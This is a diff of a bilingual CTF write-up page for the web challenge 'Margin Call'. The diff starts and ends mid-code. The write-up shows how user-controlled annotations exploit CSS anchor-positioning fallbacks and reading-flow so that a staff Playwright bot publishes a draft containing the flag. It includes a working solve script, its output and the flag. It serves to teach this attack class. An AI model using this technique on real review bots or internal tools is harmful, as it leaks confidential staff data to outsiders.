+
+<span class="k">def</span><span class="w"> </span><span class="nf">main</span><span class="p">():</span>
+    <span class="n">username</span> <span class="o">=</span> <span class="s2">&quot;k_&quot;</span> <span class="o">+</span> <span class="n">secrets</span><span class="o">.</span><span class="n">token_hex</span><span class="p">(</span><span class="mi">5</span><span class="p">)</span>
+    <span class="n">password</span> <span class="o">=</span> <span class="s2">&quot;M4rginCall-&quot;</span> <span class="o">+</span> <span class="n">secrets</span><span class="o">.</span><span class="n">token_hex</span><span class="p">(</span><span class="mi">8</span><span class="p">)</span>
+    <span class="nb">print</span><span class="p">(</span><span class="sa">f</span><span class="s2">&quot;[*] Compte client : </span><span class="si">{</span><span class="n">username</span><span class="si">}</span><span class="s2">&quot;</span><span class="p">)</span>
+
+    <span class="n">html</span> <span class="o">=</span> <span class="n">get</span><span class="p">(</span><span class="s2">&quot;/register&quot;</span><span class="p">)</span><span class="o">.</span><span class="n">text</span>
+    <span class="n">post</span><span class="p">(</span><span class="s2">&quot;/register&quot;</span><span class="p">,</span> <span class="p">{</span><span class="s2">&quot;username&quot;</span><span class="p">:</span> <span class="n">username</span><span class="p">,</span> <span class="s2">&quot;password&quot;</span><span class="p">:</span> <span class="n">password</span><span class="p">,</span> <span class="s2">&quot;token&quot;</span><span class="p">:</span> <span class="n">token_from</span><span class="p">(</span><span class="n">html</span><span class="p">)})</span>
+
+    <span class="n">html</span> <span class="o">=</span> <span class="n">get</span><span class="p">(</span><span class="s2">&quot;/cases/new&quot;</span><span class="p">)</span><span class="o">.</span><span class="n">text</span>
+    <span class="n">r</span> <span class="o">=</span> <span class="n">post</span><span class="p">(</span><span class="s2">&quot;/cases/new&quot;</span><span class="p">,</span> <span class="p">{</span>
+        <span class="s2">&quot;subject&quot;</span><span class="p">:</span> <span class="s2">&quot;Localization review&quot;</span><span class="p">,</span>
+        <span class="s2">&quot;source_lang&quot;</span><span class="p">:</span> <span class="s2">&quot;en&quot;</span><span class="p">,</span>
+        <span class="s2">&quot;target_lang&quot;</span><span class="p">:</span> <span class="s2">&quot;fr&quot;</span><span class="p">,</span>
+        <span class="s2">&quot;brief&quot;</span><span class="p">:</span> <span class="s2">&quot;Please review the terminology and context of this localization case.&quot;</span><span class="p">,</span>
+        <span class="s2">&quot;token&quot;</span><span class="p">:</span> <span class="n">token_from</span><span class="p">(</span><span class="n">html</span><span class="p">),</span>
+    <span class="p">},</span> <span class="n">allow_redirects</span><span class="o">=</span><span class="kc">True</span><span class="p">)</span>
+    <span class="n">m</span> <span class="o">=</span> <span class="n">re</span><span class="o">.</span><span class="n">search</span><span class="p">(</span><span class="sa">r</span><span class="s2">&quot;/cases/(\d+)&quot;</span><span class="p">,</span> <span class="n">r</span><span class="o">.</span><span class="n">url</span><span class="p">)</span>
+    <span class="k">if</span> <span class="ow">not</span> <span class="n">m</span><span class="p">:</span>
+        <span class="k">raise</span> <span class="ne">RuntimeError</span><span class="p">(</span><span class="s2">&quot;Impossible de déterminer l&#39;id du cas&quot;</span><span class="p">)</span>
+    <span class="n">case_id</span> <span class="o">=</span> <span class="nb">int</span><span class="p">(</span><span class="n">m</span><span class="o">.</span><span class="n">group</span><span class="p">(</span><span class="mi">1</span><span class="p">))</span>
+    <span class="nb">print</span><span class="p">(</span><span class="sa">f</span><span class="s2">&quot;[*] Cas créé : #</span><span class="si">{</span><span class="n">case_id</span><span class="si">}</span><span class="s2">&quot;</span><span class="p">)</span>
+
+    <span class="c1"># Ordre important pour la grille CSS (grid-auto-flow: row dense) :</span>
+    <span class="c1">#   1) terminology (1 colonne) -&gt; row1 col1</span>
+    <span class="c1">#   2..5) source (2 colonnes) -&gt; rangées suivantes</span>
+    <span class="c1">#   6) context (1 colonne) -&gt; grâce au dense, remplit row1 col2 !</span>
+    <span class="c1"># Le dernier .context-pin (dernier dans le DOM) se retrouve alors tout en</span>
+    <span class="c1"># haut (y ~ 121 &lt; 166 = hauteur du tray), ce qui force le fallback flip-block.</span>
+    <span class="c1"># Le dernier titre est en arabe : l&#39;attribut dir=&quot;auto&quot; du &lt;header&gt; passe en</span>
+    <span class="c1"># RTL, la broche (.context-pin) est alors placée à DROITE de la carte</span>
+    <span class="c1"># (x ~ 915). Avec hide-scrollbars (largeur de viewport 1000), le placement</span>
+    <span class="c1"># ci-dessous à droite (x ~ 929 + 224 = 1153) déborde : flip-block seul ne</span>
+    <span class="c1"># suffit plus, il faut aussi flip-inline -&gt; fallback composite</span>
+    <span class="c1"># « flip-block flip-inline » qui déclenche la @container anchored(...).</span>
+    <span class="n">annotations</span> <span class="o">=</span> <span class="p">[</span>
+        <span class="p">(</span><span class="s2">&quot;terminology&quot;</span><span class="p">,</span> <span class="s2">&quot;Term one&quot;</span><span class="p">,</span> <span class="s2">&quot;Short excerpt.&quot;</span><span class="p">),</span>
+        <span class="p">(</span><span class="s2">&quot;source&quot;</span><span class="p">,</span> <span class="s2">&quot;Source one&quot;</span><span class="p">,</span> <span class="s2">&quot;Short excerpt.&quot;</span><span class="p">),</span>
+        <span class="p">(</span><span class="s2">&quot;source&quot;</span><span class="p">,</span> <span class="s2">&quot;Source two&quot;</span><span class="p">,</span> <span class="s2">&quot;Short excerpt.&quot;</span><span class="p">),</span>
+        <span class="p">(</span><span class="s2">&quot;source&quot;</span><span class="p">,</span> <span class="s2">&quot;Source three&quot;</span><span class="p">,</span> <span class="s2">&quot;Short excerpt.&quot;</span><span class="p">),</span>
+        <span class="p">(</span><span class="s2">&quot;source&quot;</span><span class="p">,</span> <span class="s2">&quot;Source four&quot;</span><span class="p">,</span> <span class="s2">&quot;Short excerpt.&quot;</span><span class="p">),</span>
+        <span class="p">(</span><span class="s2">&quot;context&quot;</span><span class="p">,</span> <span class="s2">&quot;نص عربي&quot;</span><span class="p">,</span> <span class="s2">&quot;Short excerpt.&quot;</span><span class="p">),</span>
+    <span class="p">]</span>
+    <span class="k">for</span> <span class="n">kind</span><span class="p">,</span> <span class="n">heading</span><span class="p">,</span> <span class="n">excerpt</span> <span class="ow">in</span> <span class="n">annotations</span><span class="p">:</span>
+        <span class="n">html</span> <span class="o">=</span> <span class="n">get</span><span class="p">(</span><span class="sa">f</span><span class="s2">&quot;/cases/</span><span class="si">{</span><span class="n">case_id</span><span class="si">}</span><span class="s2">&quot;</span><span class="p">)</span><span class="o">.</span><span class="n">text</span>
+        <span class="n">post</span><span class="p">(</span><span class="sa">f</span><span class="s2">&quot;/cases/</span><span class="si">{</span><span class="n">case_id</span><span class="si">}</span><span class="s2">/annotations&quot;</span><span class="p">,</span> <span class="p">{</span>
+            <span class="s2">&quot;heading&quot;</span><span class="p">:</span> <span class="n">heading</span><span class="p">,</span>
+            <span class="s2">&quot;excerpt&quot;</span><span class="p">:</span> <span class="n">excerpt</span><span class="p">,</span>
+            <span class="s2">&quot;kind&quot;</span><span class="p">:</span> <span class="n">kind</span><span class="p">,</span>
+            <span class="s2">&quot;token&quot;</span><span class="p">:</span> <span class="n">token_from</span><span class="p">(</span><span class="n">html</span><span class="p">),</span>
+        <span class="p">})</span>
+    <span class="nb">print</span><span class="p">(</span><span class="s2">&quot;[*] 6 annotations ajoutées (grille dense, dernière en haut à droite)&quot;</span><span class="p">)</span>
+
+    <span class="n">html</span> <span class="o">=</span> <span class="n">get</span><span class="p">(</span><span class="sa">f</span><span class="s2">&quot;/cases/</span><span class="si">{</span><span class="n">case_id</span><span class="si">}</span><span class="s2">&quot;</span><span class="p">)</span><span class="o">.</span><span class="n">text</span>
+    <span class="n">post</span><span class="p">(</span><span class="sa">f</span><span class="s2">&quot;/cases/</span><span class="si">{</span><span class="n">case_id</span><span class="si">}</span><span class="s2">/submit&quot;</span><span class="p">,</span> <span class="p">{</span><span class="s2">&quot;token&quot;</span><span class="p">:</span> <span class="n">token_from</span><span class="p">(</span><span class="n">html</span><span class="p">)})</span>
+    <span class="nb">print</span><span class="p">(</span><span class="s2">&quot;[*] Cas soumis à la file de revue ; attente du bot...&quot;</span><span class="p">)</span>
+
+    <span class="n">deadline</span> <span class="o">=</span> <span class="n">time</span><span class="o">.</span><span class="n">time</span><span class="p">()</span> <span class="o">+</span> <span class="mi">90</span>
+    <span class="k">while</span> <span class="n">time</span><span class="o">.</span><span class="n">time</span><span class="p">()</span> <span class="o">&lt;</span> <span class="n">deadline</span><span class="p">:</span>
+        <span class="n">html</span> <span class="o">=</span> <span class="n">get</span><span class="p">(</span><span class="sa">f</span><span class="s2">&quot;/cases/</span><span class="si">{</span><span class="n">case_id</span><span class="si">}</span><span class="s2">&quot;</span><span class="p">)</span><span class="o">.</span><span class="n">text</span>
+        <span class="n">m</span> <span class="o">=</span> <span class="n">re</span><span class="o">.</span><span class="n">search</span><span class="p">(</span><span class="sa">r</span><span class="s2">&quot;shellmates\{[^}]+\}&quot;</span><span class="p">,</span> <span class="n">html</span><span class="p">)</span>
+        <span class="k">if</span> <span class="n">m</span><span class="p">:</span>
+            <span class="n">flag</span> <span class="o">=</span> <span class="n">m</span><span class="o">.</span><span class="n">group</span><span class="p">(</span><span class="mi">0</span><span class="p">)</span>
+            <span class="nb">print</span><span class="p">(</span><span class="sa">f</span><span class="s2">&quot;[+] Flag récupéré : </span><span class="si">{</span><span class="n">flag</span><span class="si">}</span><span class="s2">&quot;</span><span class="p">)</span>
+            <span class="k">return</span> <span class="n">flag</span>
+        <span class="n">time</span><span class="o">.</span><span class="n">sleep</span><span class="p">(</span><span class="mi">2</span><span class="p">)</span>
+
+    <span class="nb">print</span><span class="p">(</span><span class="s2">&quot;[-] Le flag n&#39;est pas apparu dans la conversation du client (timeout).&quot;</span><span class="p">)</span>
+    <span class="k">return</span> <span class="kc">None</span>
+
+<span class="k">if</span> <span class="vm">__name__</span> <span class="o">==</span> <span class="s2">&quot;__main__&quot;</span><span class="p">:</span>
+    <span class="n">flag</span> <span class="o">=</span> <span class="n">main</span><span class="p">()</span>
+    <span class="n">sys</span><span class="o">.</span><span class="n">exit</span><span class="p">(</span><span class="mi">0</span> <span class="k">if</span> <span class="n">flag</span> <span class="k">else</span> <span class="mi">1</span><span class="p">)</span></code></pre></div>
+<h2 id="sur-le-service-distant">Sur le service distant</h2>
+<p>On lance simplement :</p>
 <div class="code-block" data-lang="bash"><div class="code-head"><span class="code-lang">bash</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="nb">cd</span><span class="w"> </span>challenges/web/margin-call
 python3<span class="w"> </span>solve.py</code></pre></div>
-<p>Sortie réelle (condensée) :</p>
+<p>La sortie réelle, condensée, ressemble à ceci :</p>
 <div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>[*] Compte client : k_509730924b
 [*] Cas créé : #11
 [*] 6 annotations ajoutées (grille dense, dernière en haut à droite)
@@ -228,17 +304,204 @@ Case 11: Localization review
 Internal reference: shellmates{th3_m4rg1n_m4d3_th3_c4ll}
 
 Please confirm terminology and context before replying to the client.</code></pre></div>
-<h2 id="resolution-flag">Résolution / flag</h2>
+<p>Le flag est donc :</p>
 <div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>shellmates{th3_m4rg1n_m4d3_th3_c4ll}</code></pre></div>
-<h2 id="pourquoi-ca-marche-lecons-debutant">Pourquoi ça marche / leçons débutant</h2>
-<ul>
-<li><strong>Interface staff = surface d&rsquo;attaque</strong> : le flag est dans un champ pré-rempli et le bot interagit avec l&rsquo;UI comme un humain. Contrôler le layout d&rsquo;une page que le bot va lire (via des données utilisateur rendues dans des cartes) suffit à changer l&rsquo;action déclenchée.</li>
-<li><strong>Ordre visuel ≠ ordre DOM</strong> : <code>reading-flow: flex-visual</code> fait que Tab suit l&rsquo;ordre visuel d&rsquo;un flex. Avec <code>flex-direction: row-reverse</code>, le premier bouton focusable devient le dernier du DOM.</li>
-<li><strong>CSS anchor positioning et fallbacks</strong> : une <code>@container anchored(fallback: ...)</code> permet de styler différemment selon le placement choisi par le navigateur. Il faut connaître la géométrie réelle (viewport, largeur de la barre, position de l&rsquo;ancre) pour déclencher le bon fallback.</li>
-<li><strong>Détails d&rsquo;environnement</strong> : Playwright headless masque les barres de défilement (<code>--hide-scrollbars</code>), ce qui change la largeur disponible et donc les fallbacks. Un test dans un navigateur « classique » avec scrollbar de 15 px peut donner un résultat différent ! C&rsquo;est ce qui a fait échouer la première tentative (fallback <code>flip-block</code> seul au lieu du fallback composite).</li>
-<li><strong><code>dir="auto"</code> et bidi</strong> : un champ multilingue peut changer l&rsquo;ordre visuel d&rsquo;un flex en RTL. Ici c&rsquo;est le levier qui déplace l&rsquo;épingle et force le fallback horizontal.</li>
-<li><strong>Côté défense</strong> : ne pas laisser un bot privilégié interpréter un DOM dont l&rsquo;ordre/position dépend de données client ; verrouiller l&rsquo;ordre de tabulation, désactiver <code>reading-flow</code>, ou utiliser un formulaire avec une action unique et un contrôle serveur du mode.</li>
-</ul>
+      </div>
+      <div class="article-body" data-lang-body="en" hidden>
+<p>Margin Call is a whitebox web challenge by opxp, with a client service at <code>https://web-margin-call.challenges.bsides.shellmates.club</code> and a staff portal at <code>https://review-web-margin-call.challenges.bsides.shellmates.club</code>. The description sets the scene:</p>
+<blockquote>
+<p>our multilingual review team handles source passages and internal notes
+usually the editor knows which actions belong in the margin
+submit a case and see whether the workflow agrees</p>
+</blockquote>
+<p>The <em>Marginalia</em> application is a multilingual editorial review platform. A client creates a case, adds annotations to it (source excerpts, terminology, context), and submits it to the review team. A Playwright bot then opens the case in the staff interface (<code>/staff/cases/&lt;id&gt;</code>) and saves a reply from the editor. The flag is never present on the client side: it is injected into the staff-side draft as <code>Internal reference: {FLAG}</code>. The whole point is to make the bot click &ldquo;Send reply&rdquo; instead of &ldquo;Save internal&rdquo;, so that the draft gets published into the conversation visible to the client.</p>
+<h2 id="en-the-bot-the-form-and-the-first-button">The bot, the form, and the first button</h2>
+<p>The <code>dist.zip</code> archive contains the entire application: <code>challenge/app/main.py</code> with the client and staff FastAPI routes, the <code>staff_case.html</code> and <code>case_detail.html</code> templates, the stylesheet <code>challenge/app/static/review.css</code>, the Playwright worker <code>bot/worker.py</code>, and a <code>docker-compose.yml</code> with the <code>web</code> (client), <code>review</code> (staff), <code>queue</code> and <code>bot</code> services.</p>
+<p>In <code>bot/worker.py</code>, <code>review(case_id)</code> logs in to the staff origin with the <code>moderator</code> account, opens <code>/staff/cases/&lt;id&gt;</code>, focuses the <code>#review-message</code> textarea (which already holds the draft containing the flag), then presses <strong>Tab</strong> followed by <strong>Enter</strong>:</p>
+<div class="code-block" data-lang="python"><div class="code-head"><span class="code-lang">python</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="k">await</span> <span class="n">page</span><span class="o">.</span><span class="n">locator</span><span class="p">(</span><span class="s1">&#39;#review-message&#39;</span><span class="p">)</span><span class="o">.</span><span class="n">focus</span><span class="p">()</span>
+<span class="k">await</span> <span class="n">page</span><span class="o">.</span><span class="n">keyboard</span><span class="o">.</span><span class="n">press</span><span class="p">(</span><span class="s1">&#39;Tab&#39;</span><span class="p">)</span>
+<span class="k">async</span> <span class="k">with</span> <span class="n">page</span><span class="o">.</span><span class="n">expect_response</span><span class="p">(</span><span class="k">lambda</span> <span class="n">r</span><span class="p">:</span> <span class="n">r</span><span class="o">.</span><span class="n">request</span><span class="o">.</span><span class="n">method</span> <span class="o">==</span> <span class="s1">&#39;POST&#39;</span>
+        <span class="ow">and</span> <span class="n">r</span><span class="o">.</span><span class="n">url</span><span class="o">.</span><span class="n">endswith</span><span class="p">(</span><span class="sa">f</span><span class="s1">&#39;/staff/cases/</span><span class="si">{</span><span class="nb">int</span><span class="p">(</span><span class="n">case_id</span><span class="p">)</span><span class="si">}</span><span class="s1">/respond&#39;</span><span class="p">)):</span>
+    <span class="k">await</span> <span class="n">page</span><span class="o">.</span><span class="n">keyboard</span><span class="o">.</span><span class="n">press</span><span class="p">(</span><span class="s1">&#39;Enter&#39;</span><span class="p">)</span></code></pre></div>
+<p>In <code>staff_case.html</code>, the textarea is followed by two buttons tied to the same <code>#moderator-response</code> form:</p>
+<div class="code-block" data-lang="html"><div class="code-head"><span class="code-lang">html</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="p">&lt;</span><span class="nt">button</span> <span class="na">class</span><span class="o">=</span><span class="s">&quot;tray-btn save&quot;</span> <span class="na">type</span><span class="o">=</span><span class="s">&quot;submit&quot;</span> <span class="na">form</span><span class="o">=</span><span class="s">&quot;moderator-response&quot;</span>
+        <span class="na">name</span><span class="o">=</span><span class="s">&quot;mode&quot;</span> <span class="na">value</span><span class="o">=</span><span class="s">&quot;draft&quot;</span><span class="p">&gt;&lt;</span><span class="nt">strong</span><span class="p">&gt;</span>Save internal<span class="p">&lt;/</span><span class="nt">strong</span><span class="p">&gt;</span>...<span class="p">&lt;/</span><span class="nt">button</span><span class="p">&gt;</span>
+<span class="p">&lt;</span><span class="nt">button</span> <span class="na">class</span><span class="o">=</span><span class="s">&quot;tray-btn send&quot;</span> <span class="na">type</span><span class="o">=</span><span class="s">&quot;submit&quot;</span> <span class="na">form</span><span class="o">=</span><span class="s">&quot;moderator-response&quot;</span>
+        <span class="na">name</span><span class="o">=</span><span class="s">&quot;mode&quot;</span> <span class="na">value</span><span class="o">=</span><span class="s">&quot;publish&quot;</span><span class="p">&gt;&lt;</span><span class="nt">strong</span><span class="p">&gt;</span>Send reply<span class="p">&lt;/</span><span class="nt">strong</span><span class="p">&gt;</span>...<span class="p">&lt;/</span><span class="nt">button</span><span class="p">&gt;</span></code></pre></div>
+<p>In DOM order, &ldquo;Save internal&rdquo; is the first button. A plain Tab from the textarea therefore selects <code>mode=draft</code>, and <code>staff_respond()</code> creates a message with <code>visibility='internal'</code>: the client sees nothing. For the flag to leak, keyboard focus must reach <strong>&ldquo;Send reply&rdquo;</strong> (<code>mode=publish</code>). In other words, we need to manipulate the staff interface&rsquo;s tab order using data we control, since our annotations are rendered in that page.</p>
+<h2 id="en-the-css-that-reverses-the-tab-order">The CSS that reverses the tab order</h2>
+<p>The <code>review.css</code> stylesheet deliberately uses two recent CSS features. First, every <code>.context-pin</code> — the small orange pins in the annotation cards and in the summary — carries <code>anchor-name: --review-control</code>. When several elements share the same <code>anchor-name</code>, the browser picks the last one in DOM order, here the pin of the last annotation. The action tray is then positioned against that anchor:</p>
+<div class="code-block" data-lang="css"><div class="code-head"><span class="code-lang">css</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="p">.</span><span class="nc">action-tray</span><span class="p">{</span>
+<span class="w">  </span><span class="k">position</span><span class="p">:</span><span class="w"> </span><span class="kc">fixed</span><span class="p">;</span>
+<span class="w">  </span><span class="n">position-anchor</span><span class="p">:</span><span class="w"> </span><span class="o">--</span><span class="n">review-control</span><span class="p">;</span>
+<span class="w">  </span><span class="n">position-area</span><span class="p">:</span><span class="w"> </span><span class="kc">top</span><span class="w"> </span><span class="kc">right</span><span class="p">;</span>
+<span class="w">  </span><span class="n">position-try-fallbacks</span><span class="p">:</span><span class="w"> </span><span class="kc">flip</span><span class="o">-</span><span class="kc">block</span><span class="p">,</span><span class="w"> </span><span class="kc">flip</span><span class="o">-</span><span class="kc">inline</span><span class="p">,</span><span class="w"> </span><span class="kc">flip</span><span class="o">-</span><span class="kc">block</span><span class="w"> </span><span class="kc">flip</span><span class="o">-</span><span class="kc">inline</span><span class="p">;</span>
+<span class="w">  </span><span class="k">container-type</span><span class="p">:</span><span class="w"> </span><span class="n">anchored</span><span class="p">;</span>
+<span class="p">}</span>
+<span class="p">.</span><span class="nc">action-row</span><span class="p">{</span>
+<span class="w">  </span><span class="k">display</span><span class="p">:</span><span class="kc">flex</span><span class="p">;</span>
+<span class="w">  </span><span class="k">flex-direction</span><span class="p">:</span><span class="kc">row</span><span class="p">;</span>
+<span class="w">  </span><span class="n">reading-flow</span><span class="p">:</span><span class="kc">flex</span><span class="o">-</span><span class="n">visual</span><span class="p">;</span>
+<span class="p">}</span>
+<span class="p">@</span><span class="k">container</span><span class="w"> </span><span class="nt">anchored</span><span class="o">(</span><span class="nt">fallback</span><span class="o">:</span><span class="w"> </span><span class="nt">flip-block</span><span class="w"> </span><span class="nt">flip-inline</span><span class="o">)</span><span class="p">{</span>
+<span class="w">  </span><span class="p">.</span><span class="nc">action-row</span><span class="p">{</span><span class="k">flex-direction</span><span class="p">:</span><span class="kc">row-reverse</span><span class="p">}</span>
+<span class="p">}</span></code></pre></div>
+<p><code>reading-flow: flex-visual</code> tells the browser that the tab order follows the <strong>visual</strong> order of the flex container, not the DOM order. If the action tray lands in the composite fallback <code>flip-block flip-inline</code>, the <code>@container anchored(fallback: flip-block flip-inline)</code> rule applies, <code>.action-row</code> switches to <code>row-reverse</code>, and &ldquo;Send reply&rdquo; becomes the first button reachable with Tab. The bot then presses <code>mode=publish</code> and publishes the draft containing the flag.</p>
+<h2 id="en-forcing-both-overflows-with-six-annotations">Forcing both overflows with six annotations</h2>
+<p>The first step was to reproduce the worker locally with Docker/uvicorn and test the staff page in Chromium 143+ with Playwright 1.57, the Dockerfile version. With simple annotations, Tab selects &ldquo;Save internal&rdquo; as expected: nothing happens. We need to understand how to force the exact composite fallback <code>flip-block flip-inline</code>, rather than a plain <code>flip-block</code>.</p>
+<p>The annotation grid is defined as follows:</p>
+<div class="code-block" data-lang="css"><div class="code-head"><span class="code-lang">css</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="p">.</span><span class="nc">reference-cards</span><span class="p">{</span>
+<span class="w">  </span><span class="k">display</span><span class="p">:</span><span class="k">grid</span><span class="p">;</span>
+<span class="w">  </span><span class="k">grid-template-columns</span><span class="p">:</span><span class="nf">repeat</span><span class="p">(</span><span class="mi">2</span><span class="p">,</span><span class="nf">minmax</span><span class="p">(</span><span class="mi">0</span><span class="p">,</span><span class="mi">1</span><span class="n">fr</span><span class="p">));</span>
+<span class="w">  </span><span class="k">grid-auto-flow</span><span class="p">:</span><span class="kc">row</span><span class="w"> </span><span class="n">dense</span><span class="p">;</span>
+<span class="w">  </span><span class="err">...</span>
+<span class="p">}</span>
+<span class="p">.</span><span class="nc">reference-snippet</span><span class="o">[</span><span class="nt">data-kind</span><span class="o">=</span><span class="s2">&quot;source&quot;</span><span class="o">]</span><span class="p">{</span><span class="k">grid-column</span><span class="p">:</span><span class="n">span</span><span class="w"> </span><span class="mi">2</span><span class="p">}</span></code></pre></div>
+<p>The <code>terminology</code> and <code>context</code> kinds take one column, while <code>source</code> spans both. To place the last annotation in DOM order (the one used as the anchor) at the very top of the viewport, we send six annotations in this order: <code>terminology</code>, then four <code>source</code>, then <code>context</code>. With <code>grid-auto-flow: row dense</code>, the sixth annotation (<code>context</code>, one column) is moved into the hole in the first row, column 2: it ends up at the top right. Its pin sits around <code>y = 121</code>, so the tray&rsquo;s preferred &ldquo;above&rdquo; placement (166 px tall) would overflow the top of the viewport. The <code>flip-block</code> fallback therefore applies and puts the tray below the anchor.</p>
+<p>On the first attempt, however, the plain <code>flip-block</code> fallback alone did not trigger the container query. The tray is 224 px wide and still fit on the right side of the 1000 px viewport (Playwright launches Chromium with <code>--hide-scrollbars</code>, so the usable width is 1000 px rather than 985 px). We also had to force a horizontal overflow.</p>
+<p>The lever comes from <code>dir="auto"</code> on each annotation heading in <code>staff_case.html</code>:</p>
+<div class="code-block" data-lang="html"><div class="code-head"><span class="code-lang">html</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="p">&lt;</span><span class="nt">header</span> <span class="na">class</span><span class="o">=</span><span class="s">&quot;reference-heading&quot;</span> <span class="na">dir</span><span class="o">=</span><span class="s">&quot;auto&quot;</span><span class="p">&gt;</span>
+  <span class="p">&lt;</span><span class="nt">span</span> <span class="na">class</span><span class="o">=</span><span class="s">&quot;context-pin&quot;</span><span class="p">&gt;&lt;/</span><span class="nt">span</span><span class="p">&gt;</span>
+  <span class="p">&lt;</span><span class="nt">span</span> <span class="na">class</span><span class="o">=</span><span class="s">&quot;reference-title&quot;</span><span class="p">&gt;</span>{{ mark.heading }}<span class="p">&lt;/</span><span class="nt">span</span><span class="p">&gt;</span>
+<span class="p">&lt;/</span><span class="nt">header</span><span class="p">&gt;</span></code></pre></div>
+<p>If the last annotation&rsquo;s title is in Arabic, <code>dir="auto"</code> switches the header to RTL; the pin, the first flex item, ends up against the <strong>right</strong> edge of the card, around <code>x ≈ 915</code>. The action tray placed to the right of the anchor would then overflow (<code>929 + 224 &gt; 1000</code>), making the composite <code>flip-block flip-inline</code> fallback the only valid one. The <code>@container anchored(fallback: flip-block flip-inline)</code> rule fires, <code>.action-row</code> becomes <code>row-reverse</code>, and Tab from <code>#review-message</code> reaches &ldquo;Send reply&rdquo;. Local verification in Chromium/Playwright 143.0.7499.4 confirms the tray is in <code>row-reverse</code>, the focused element after Tab has value <code>publish</code>, and the bot&rsquo;s Enter publishes the staff draft to the client side.</p>
+<h2 id="en-the-exploit-script">The exploit script</h2>
+<p>The script <code>challenges/web/margin-call/solve.py</code> automates the whole chain: it creates a random client account, creates a case, adds the six annotations (the last one titled <code>نص عربي</code>), submits it to the review queue, then polls the client page <code>/cases/&lt;id&gt;</code> looking for <code>shellmates{...}</code>.</p>
+<div class="code-block" data-lang="python"><div class="code-head"><span class="code-lang">python</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="ch">#!/usr/bin/env python3</span>
+<span class="sd">&quot;&quot;&quot;Margin Call (web, id 70) — exploit du bot de revue via CSS reading-flow.</span>
+
+<span class="sd">Principe :</span>
+<span class="sd">  - On crée un compte client, un cas avec 6 annotations.</span>
+<span class="sd">  - Le worker (Playwright, Chromium &gt;= 143) ouvre /staff/cases/&lt;id&gt;, focalise</span>
+<span class="sd">    #review-message, appuie sur Tab puis Entrée.</span>
+<span class="sd">  - La barre d&#39;actions (.action-tray) est ancrée (CSS anchor positioning) au</span>
+<span class="sd">    DERNIER .context-pin de la page (dernière annotation, ordre DOM).</span>
+<span class="sd">    Avec une grille dense et une dernière annotation placée dans la case</span>
+<span class="sd">    en haut à droite, la position préférée « top right » déborde en haut :</span>
+<span class="sd">    le fallback flip-block s&#39;applique.</span>
+<span class="sd">    La @container anchored(fallback: ...) passe alors .action-row en</span>
+<span class="sd">    row-reverse, et reading-flow:flex-visual inverse l&#39;ordre de tabulation :</span>
+<span class="sd">    Tab depuis le textarea atteint « Send reply » (mode=publish) au lieu de</span>
+<span class="sd">    « Save internal » (mode=draft).</span>
+<span class="sd">  - Le bot publie donc le brouillon préparé côté staff, qui contient le flag,</span>
+<span class="sd">    dans la conversation visible par le client.</span>
+<span class="sd">&quot;&quot;&quot;</span>
+<span class="kn">import</span><span class="w"> </span><span class="nn">re</span>
+<span class="kn">import</span><span class="w"> </span><span class="nn">sys</span>
+<span class="kn">import</span><span class="w"> </span><span class="nn">time</span>
+<span class="kn">import</span><span class="w"> </span><span class="nn">secrets</span>
+<span class="kn">import</span><span class="w"> </span><span class="nn">requests</span>
+
+<span class="n">BASE</span> <span class="o">=</span> <span class="s2">&quot;https://web-margin-call.challenges.bsides.shellmates.club&quot;</span>
+<span class="n">SESSION</span> <span class="o">=</span> <span class="n">requests</span><span class="o">.</span><span class="n">Session</span><span class="p">()</span>
+<span class="n">SESSION</span><span class="o">.</span><span class="n">headers</span><span class="p">[</span><span class="s2">&quot;User-Agent&quot;</span><span class="p">]</span> <span class="o">=</span> <span class="s2">&quot;Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/148.0 Safari/537.36&quot;</span>
+
+<span class="k">def</span><span class="w"> </span><span class="nf">token_from</span><span class="p">(</span><span class="n">html</span><span class="p">:</span> <span class="nb">str</span><span class="p">)</span> <span class="o">-&gt;</span> <span class="nb">str</span><span class="p">:</span>
+    <span class="n">m</span> <span class="o">=</span> <span class="n">re</span><span class="o">.</span><span class="n">search</span><span class="p">(</span><span class="sa">r</span><span class="s1">&#39;name=&quot;token&quot; value=&quot;([^&quot;]+)&quot;&#39;</span><span class="p">,</span> <span class="n">html</span><span class="p">)</span>
+    <span class="k">if</span> <span class="ow">not</span> <span class="n">m</span><span class="p">:</span>
+        <span class="k">raise</span> <span class="ne">RuntimeError</span><span class="p">(</span><span class="s2">&quot;CSRF token introuvable&quot;</span><span class="p">)</span>
+    <span class="k">return</span> <span class="n">m</span><span class="o">.</span><span class="n">group</span><span class="p">(</span><span class="mi">1</span><span class="p">)</span>
+
+<span class="k">def</span><span class="w"> </span><span class="nf">get</span><span class="p">(</span><span class="n">path</span><span class="p">):</span>
+    <span class="n">r</span> <span class="o">=</span> <span class="n">SESSION</span><span class="o">.</span><span class="n">get</span><span class="p">(</span><span class="n">BASE</span> <span class="o">+</span> <span class="n">path</span><span class="p">,</span> <span class="n">timeout</span><span class="o">=</span><span class="mi">20</span><span class="p">)</span>
+    <span class="n">r</span><span class="o">.</span><span class="n">raise_for_status</span><span class="p">()</span>
+    <span class="k">return</span> <span class="n">r</span>
+
+<span class="k">def</span><span class="w"> </span><span class="nf">post</span><span class="p">(</span><span class="n">path</span><span class="p">,</span> <span class="n">data</span><span class="p">,</span> <span class="n">allow_redirects</span><span class="o">=</span><span class="kc">True</span><span class="p">):</span>
